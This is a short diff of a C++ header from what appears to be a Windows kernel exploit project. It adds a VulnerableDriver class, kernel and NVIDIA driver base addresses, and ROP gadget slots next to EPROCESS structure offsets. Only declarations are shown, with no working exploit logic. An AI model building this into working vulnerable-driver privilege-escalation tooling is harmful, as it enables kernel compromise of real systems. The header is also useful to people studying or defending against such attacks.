@@ -1,6 +1,8 @@
 #pragma once
 #include <windows.h>
 
+class VulnerableDriver;
+
 struct kerneloffsets {
 	UINT64 EP_ActiveProcessLinks;
 	UINT64 EP_ThreadListHead;
@@ -27,10 +29,15 @@ struct kerneloffsets {
 
 	UINT32 Syscall_NtSetQuotaInformationFile;
 
+
+	UINT64 NTOSKRNLbase;
+	UINT64 nvlddmkmbase;
+
 	UINT64 GADGET_pop_rcx_ret;
 	UINT64 GADGET_pop_rdx_ret;
 	UINT64 GADGET_pop_rax_ret;
 	UINT64 GADGET_jmp_rax;
 	UINT64 GADGET_ret;
 };
-bool initoffset(kerneloffsets& offsets, bool rop);
+bool initoffset(VulnerableDriver& driver, kerneloffsets& offsets, bool rop);
+
